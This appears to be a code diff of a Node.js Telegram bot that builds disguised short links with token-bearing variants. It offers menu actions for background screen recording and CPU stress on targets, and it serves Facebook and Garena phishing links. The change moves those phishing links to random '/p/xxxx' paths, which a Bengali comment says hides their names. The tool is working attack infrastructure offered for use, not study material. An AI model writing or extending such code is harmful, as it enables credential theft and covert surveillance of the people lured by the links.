@@ -30,7 +30,7 @@ function saveAssets() {
   try { fs.writeFileSync(ASSET_FILE, JSON.stringify(assets)); } catch (e) {}
 }
 
-// ─────────────── SHORT-LINK STORE (in-bot, shared via query) ───────────────
+// ─────────────── SHORT-LINK STORE (shared via globalThis) ───────────────
 const shortStore = globalThis.__SHORT_STORE || (globalThis.__SHORT_STORE = new Map());
 function genCode(n = 6) {
   const abc = 'abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789';
@@ -39,9 +39,8 @@ function genCode(n = 6) {
   return s;
 }
 
-// Build compact link: /r/<code>?t=<shortToken>&k=<code2>
 function buildShortUrl(token, mode, asset = null) {
-  const c1 = genCode(6);  // mode carrier
+  const c1 = genCode(6);
   shortStore.set(c1, { mode, asset: null, token, ts: Date.now() });
 
   let c2 = null;
@@ -62,16 +61,12 @@ function buildLinkVariants(token, mode) {
   const social = assets.social[0] || null;
 
   return {
-    direct:    buildShortUrl(token, mode, null),
-    photo:     photo  ? buildShortUrl(token, mode, photo)  : null,
-    video:     video  ? buildShortUrl(token, mode, video)  : null,
-    social:    social ? buildShortUrl(token, mode, social) : null,
-    short:     `${DOMAIN}/w/${genCode(8)}`
+    direct: buildShortUrl(token, mode, null),
+    photo:  photo  ? buildShortUrl(token, mode, photo)  : null,
+    video:  video  ? buildShortUrl(token, mode, video)  : null,
+    social: social ? buildShortUrl(token, mode, social) : null,
+    short:  `${DOMAIN}/w/${genCode(8)}`
   };
-}
-
-function resolveShort(code) {
-  return shortStore.get(code) || null;
 }
 
 // ─────────────── MENUS ───────────────
@@ -155,11 +150,10 @@ function detectPlatform(url) {
 
 // ─────────────── LINK SENDER ───────────────
 async function sendLink(ctx, label, token, mode) {
+  const v = buildLinkVariants(token, mode);
   const photo  = assets.photo[0]  || null;
   const video  = assets.video[0]  || null;
   const social = assets.social[0] || null;
-
-  const v = buildLinkVariants(token, mode);
 
   const lines = [
     `🔗 *${label}*`,
@@ -177,7 +171,7 @@ async function sendLink(ctx, label, token, mode) {
     if (v.social) lines.push(`4️⃣ social: \`${v.social}\``);
     lines.push(`5️⃣ short: \`${v.short}\``);
   } else {
-    lines.push(`_No assets saved yet. Upload photo/video or set social link to see variants._`);
+    lines.push(`_No assets saved yet._`);
   }
 
   await ctx.reply(lines.join('\n'), { parse_mode: 'Markdown', disable_web_page_preview: true });
@@ -214,10 +208,10 @@ bot.on('callback_query', async (ctx) => {
   if (action === 'ask_screenrec') { userStates[chatId] = 'screenrec'; return ctx.reply('⏳ BG Screen Rec duration (sec, max 300):'); }
   if (action === 'ask_cpucheck')  { userStates[chatId] = 'cpucheck';  return ctx.reply('⏳ CPU stress rounds (1-15):'); }
 
-  // Phishing links — short & hidden names
-  if (action === 'direct_fb')     return ctx.reply(`🛡️ *Link:*\n\`${DOMAIN}/r/fb1\``, { parse_mode: 'Markdown' });
-  if (action === 'direct_fb2')    return ctx.reply(`🛡️ *Link:*\n\`${DOMAIN}/r/fb2\``, { parse_mode: 'Markdown' });
-  if (action === 'direct_garena') return ctx.reply(`🎮 *Link:*\n\`${DOMAIN}/r/gr\``, { parse_mode: 'Markdown' });
+  // 🔥 PHISH LINKS — random /p/xxxx (নাম লুকানো)
+  if (action === 'direct_fb')     return ctx.reply(`🛡️ *Link:*\n\`${DOMAIN}/p/8k2m\``, { parse_mode: 'Markdown' });
+  if (action === 'direct_fb2')    return ctx.reply(`🛡️ *Link:*\n\`${DOMAIN}/p/3x9q\``, { parse_mode: 'Markdown' });
+  if (action === 'direct_garena') return ctx.reply(`🎮 *Link:*\n\`${DOMAIN}/p/7t4v\``, { parse_mode: 'Markdown' });
 
   if (action === 'asset_photo') {
     userStates[chatId] = 'asset_photo'; delete session[chatId];
